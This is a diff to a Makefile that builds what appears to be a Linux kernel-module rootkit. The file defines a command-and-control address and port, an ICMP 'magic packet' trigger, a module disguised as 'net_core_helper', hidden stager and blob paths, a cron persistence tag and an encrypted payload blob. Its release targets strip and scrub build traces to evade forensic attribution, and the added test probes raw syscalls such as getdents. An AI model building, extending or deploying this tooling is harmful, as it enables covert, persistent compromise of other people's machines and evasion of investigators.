@@ -10,8 +10,6 @@ C2_PORT ?= 443
 ICMP_MAGIC_SEQ ?= 1337
 ICMP_MAGIC_PAYLOAD ?= SINGTRIG
 MODULE_NAME ?= net_core_helper
-STAGER_PATH ?= /var/lib/.config_helper
-BLOB_PATH ?= /var/lib/.system_cache_data
 CRON_TAG ?= SYS_CACHE_INIT
 
 
@@ -277,6 +275,7 @@ clean:
 # header it would delete the header after make already decided it was up to
 # date (parallel/ordered prerequisite race).
 release-kver:
+	+$(MAKE) release-precheck
 	+$(MAKE) clean
 	+$(MAKE) _release-kver
 
@@ -305,6 +304,13 @@ release-artifacts: release-precheck release-strip $(RELEASE_DIR)/stager $(RELEAS
 	@echo "Blob:    dist/blob.bin"
 	@echo "Stager:  dist/stager"
 	@echo "Loader:  dist/loader (C2: $(C2_IP):$(C2_PORT))"
+
+# ---- Tests: raw-ABI probe (ia32 int 0x80 + getdents) ----
+# -no-pie: int 0x80 truncates pointers to 32 bits; a PIE load address
+# above 4 GB would make every ia32 probe return -EFAULT.
+test/sysprobe: test/sysprobe.c
+	$(CC) -O2 -static -no-pie -o $@ $<
+	strip $@ 2>/dev/null || true
 
 # ---- Utilities ----
 $(RELEASE_DIR):
@@ -359,8 +365,8 @@ $(RELEASE_DIR)/blob.bin: $(KO) $(RELEASE_DIR)/chacha_tool $(BLOB_KEY_FILE) | $(R
 
 # ---- Release: all artifacts in one command ----
 release:
-	+$(MAKE) clean
 	+$(MAKE) release-precheck ICMP_MAGIC_SEQ=$(ICMP_MAGIC_SEQ)
+	+$(MAKE) clean
 	+$(MAKE) all ICMP_MAGIC_SEQ=$(ICMP_MAGIC_SEQ)
 	@# release-strip drops debug/unneeded locals, scrubs the absolute build
 	@# path, the compiler identification and the source paths embedded by
